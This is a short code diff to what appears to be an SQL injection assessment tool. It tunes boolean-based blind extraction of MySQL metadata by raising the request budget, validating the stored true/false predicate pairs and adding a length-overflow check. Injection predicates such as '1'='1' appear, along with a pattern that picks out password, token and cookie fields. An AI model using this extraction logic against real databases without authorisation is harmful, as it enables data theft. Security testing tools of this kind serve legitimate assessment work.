@@ -19,6 +19,7 @@ from swarm.engines.sql.signals import analyze_sql_error_signals
 
 MAX_UNION_COLUMNS = 20
 MAX_BOOLEAN_METADATA_REQUESTS = 1200
+MAX_BOOLEAN_EXPLORER_REQUESTS = 3600
 MIN_TIME_DELTA_MS = 1500
 _MARKER = "SWARM_UNION_7F3A91"
 _SENSITIVE = re.compile(r"(?:pass(?:word)?|secret|token|csrf|session|auth|cookie|api[_-]?key|credential)", re.I)
@@ -1460,6 +1461,9 @@ def enumerate_mysql_metadata(
                 or len(boolean_true_suffix) > 96 or len(boolean_false_suffix) > 96
                 or any(ord(ch) < 0x20 for ch in boolean_true_suffix + boolean_false_suffix)):
             raise ValueError("Persisted Boolean verification syntax is invalid.")
+        allowed_pairs = {(true_suffix, false_suffix) for _name, true_suffix, false_suffix in _boolean_pairs(context, "mysql")}
+        if (boolean_true_suffix, boolean_false_suffix) not in allowed_pairs:
+            raise ValueError("Persisted Boolean syntax does not match a supported assessment predicate pair.")
         boolean_true_hash = _digest(baseline, selected, selected + boolean_true_suffix)
         boolean_false_hash = _digest(baseline, selected, selected + boolean_false_suffix)
         # Recheck the exact true/false syntax against this worker's fresh baseline.
@@ -1476,7 +1480,7 @@ def enumerate_mysql_metadata(
 
     def boolean_predicate_result(predicate: str) -> bool | None:
         nonlocal boolean_requests, boolean_budget_exhausted
-        if boolean_requests >= MAX_BOOLEAN_METADATA_REQUESTS:
+        if boolean_requests >= MAX_BOOLEAN_EXPLORER_REQUESTS:
             boolean_budget_exhausted = True
             return None
         true_literal = next((literal for literal in ("'1'='1", '"1"="1', "1=1")
@@ -1517,6 +1521,10 @@ def enumerate_mysql_metadata(
             else:
                 high = middle
         length = low
+        if length == max_length:
+            overflow = boolean_predicate_twice(f"LENGTH(COALESCE(({expression}),''))>{max_length}")
+            if overflow is not False:
+                raise ValueError("Boolean metadata result exceeded the configured length bound.")
         if length > max_length:
             raise ValueError("Boolean metadata result exceeded the configured length bound.")
         chars = []
@@ -1543,7 +1551,7 @@ def enumerate_mysql_metadata(
 
     def run_query(label: str, marker: str, expression: str, repetition: int) -> str:
         if boolean_mode:
-            raw = extract_boolean_scalar(expression)
+            raw = extract_boolean_scalar(expression, 192)
             if not raw.startswith(marker):
                 raise ValueError(f"MySQL {label} metadata marker was not validated.")
             return raw[len(marker):]
